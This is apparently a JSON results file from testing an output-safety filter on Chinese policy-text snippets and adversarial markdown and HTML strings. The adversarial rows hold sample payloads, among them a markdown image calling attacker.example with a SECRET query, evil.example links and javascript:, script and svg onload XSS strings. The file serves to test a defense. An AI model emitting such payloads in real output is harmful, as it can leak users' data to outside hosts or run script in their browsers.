@@ -1,0 +1,617 @@
+{
+ "summary": {
+  "policy": "output-safety-v2",
+  "marked_version": "15.0.12",
+  "texts": 47,
+  "misses": 0,
+  "false_refusals": 1,
+  "false_refusal_texts": [
+   "<svg/onload=alert(1)>"
+  ]
+ },
+ "rows": [
+  {
+   "text": "这一点很重要![1]",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "注意! [1] 申请材料需加盖公章。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "重要![1][2]",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "| 项目 | 金额 |\n| --- | --- |\n| 研发补助 | 50万元 |",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "企业可申请补助[1][2]。\n\n[1] 《软件产业促进办法》第三条",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "详见[原文](https://www.gov.cn/zhengce/content_1.htm)。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://www.gov.cn/zhengce/content_1.htm"
+   ],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "原文：https://www.gov.cn/zhengce/content_1.htm 。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://www.gov.cn/zhengce/content_1.htm"
+   ],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "当 x<y 且 z>w 时不适用。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "年龄<35周岁且学历>本科",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "配置项 `timeout` 默认 30 秒。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "**必须**在*30日内*提交。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "依据《关于促进软件产业发展的若干政策》〔2023〕5号。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "补助比例为30%，最高不超过100万元！",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "重要！[1]",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "1. 申报条件\n2. 申报材料\n   - 营业执照\n   - 财务报表",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "> 引用：企业应当在规定期限内提交申请材料。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "### 申报流程\n\n先提交材料，再等待审核。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "比例<5%且>3%，补助上限为500万元。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "A类企业＜img＞全角字符不会被浏览器解析为标签。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "[跳到条款](#article-3)",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "#article-3"
+   ],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "金额区间：[10, 50]万元。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "见第(三)项[注1]。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "C++ 与 C# 开发企业均可申请。",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "满足条件之一即可：A 或 B！[见附件]",
+   "group": "legitimate",
+   "policy_safe": true,
+   "policy_kinds": [],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "agree"
+  },
+  {
+   "text": "![s](//attacker.example/p.png?d=SECRET)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "markdown_image",
+    "protocol_relative_url"
+   ],
+   "marked_image": true,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "![a [nested] label](https://evil.example/x.png)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "markdown_image",
+    "url_not_in_citations"
+   ],
+   "marked_image": true,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "![logo][x]\n\n[x]: https://evil.example/a.png",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "markdown_reference_definition",
+    "url_not_in_citations"
+   ],
+   "marked_image": true,
+   "marked_html": false,
+   "marked_links": [
+    "https://evil.example/a.png"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "! [s](x)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "relative_link_target"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<img src=//a.cn/x>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup",
+    "protocol_relative_url"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<IMG SRC='https://a.cn/x'",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup",
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://a.cn/x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<svg/onload=alert(1)>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [],
+   "marked_hazard": false,
+   "verdict": "false_refusal"
+  },
+  {
+   "text": "<a href='https://evil.example'>x</a>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup",
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "收入a<b and c>d时",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<!-- hidden -->",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<details><summary>x</summary></details>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<div 且>\n内容\n",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<script>alert(1)</script>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "html_markup"
+   ],
+   "marked_image": false,
+   "marked_html": true,
+   "marked_links": [],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[r]: https://evil.example/x\n\n[链接][r]",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "markdown_reference_definition",
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://evil.example/x",
+    "https://evil.example/x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[1]: 《软件产业促进办法》第三条",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "markdown_reference_definition"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "《软件产业促进办法》第三条"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[x](javascript:alert(1))",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "dangerous_url_scheme"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "javascript:alert(1)"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[x](//evil.example/x)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "protocol_relative_url"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "//evil.example/x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[x](/api/admin/users)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "relative_link_target"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "/api/admin/users"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "https://evil.example/x?d=SECRET",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://evil.example/x?d=SECRET"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "见 www.evil.example/x",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "http://www.evil.example/x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "<https://evil.example/x>",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://evil.example/x"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "[原文](https://www.gov.cn/zhengce/content_2.htm)",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://www.gov.cn/zhengce/content_2.htm"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  },
+  {
+   "text": "https://www.gov.cn/zhengce/content_1.htm?d=SECRET",
+   "group": "adversarial",
+   "policy_safe": false,
+   "policy_kinds": [
+    "url_not_in_citations"
+   ],
+   "marked_image": false,
+   "marked_html": false,
+   "marked_links": [
+    "https://www.gov.cn/zhengce/content_1.htm?d=SECRET"
+   ],
+   "marked_hazard": true,
+   "verdict": "agree"
+  }
+ ]
+}
